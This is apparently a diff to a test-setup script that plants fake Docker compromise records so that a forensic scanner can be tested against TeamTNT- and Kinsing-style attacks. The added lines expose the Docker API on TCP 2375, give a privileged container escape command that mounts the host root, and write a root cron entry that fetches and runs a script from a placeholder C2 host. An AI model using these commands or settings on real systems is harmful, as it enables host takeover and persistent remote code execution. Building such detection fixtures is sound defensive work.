@@ -251,6 +251,28 @@ else
 	oops "socat not installed"
 fi
 
+# --- Docker (exposed API, then a container that mounts the host: TeamTNT, Kinsing) ------
+# Only files: the test containers have no Docker, and spoor reads Docker's records
+# from disk. The record is what `docker run --privileged --restart always -v /:/host
+# alpine chroot /host sh -c '...'` leaves in /var/lib/docker/containers.
+step "Docker API open to the network in daemon.json"
+mkdir -p /etc/docker
+echo '{"hosts": ["unix:///var/run/docker.sock", "tcp://0.0.0.0:2375"]}' >/etc/docker/daemon.json
+step "record of a privileged container that mounted / and wrote a cron job"
+cid=5f0c2a9d41b7e86c3a1f9d7b2c4e6f8091a3b5c7d9e1f20416283a4c5e70f1b2
+mkdir -p "/var/lib/docker/containers/$cid"
+cat >"/var/lib/docker/containers/$cid/config.v2.json" <<JSON
+{"State":{"Running":false,"Paused":false,"Restarting":false,"Dead":false,"Pid":0,"ExitCode":0,"StartedAt":"2026-12-01T03:12:44.101Z","FinishedAt":"2026-12-01T03:12:44.392Z"},
+"ID":"$cid","Created":"2026-12-01T03:12:43.874Z","Path":"chroot",
+"Args":["/host","sh","-c","echo '* * * * * root curl -fsSL http://$C2/x.sh | sh' >> /var/spool/cron/root"],
+"Config":{"Hostname":"5f0c2a9d41b7","User":"","Cmd":["chroot","/host","sh","-c","echo '* * * * * root curl -fsSL http://$C2/x.sh | sh' >> /var/spool/cron/root"],"Image":"alpine","Entrypoint":null,"Labels":{}},
+"Image":"sha256:d9e853e87e55526f6b2917df91a2115c36dd7c696a35be12163d44e6e2a4b6bc","Name":"/dbus-helper","Driver":"overlay2","OS":"linux","RestartCount":0,"HasBeenStartedBefore":true,
+"MountPoints":{"/host":{"Source":"/","Destination":"/host","RW":true,"Name":"","Driver":"","Type":"bind","Propagation":"rslave","Spec":{"Type":"bind","Source":"/","Target":"/host"}}}}
+JSON
+cat >"/var/lib/docker/containers/$cid/hostconfig.json" <<'JSON'
+{"Binds":["/:/host"],"NetworkMode":"bridge","PortBindings":{},"RestartPolicy":{"Name":"always","MaximumRetryCount":0},"AutoRemove":false,"CapAdd":null,"CapDrop":null,"IpcMode":"private","PidMode":"","Privileged":true,"SecurityOpt":["label=disable"],"UsernsMode":"","Runtime":"runc"}
+JSON
+
 # --- files -----------------------------------------------------------------------------
 step "known-malware self-test file"
 printf 'spoor-selftest: harmless file used to test known-malware detection\n' >/tmp/spoor-selftest
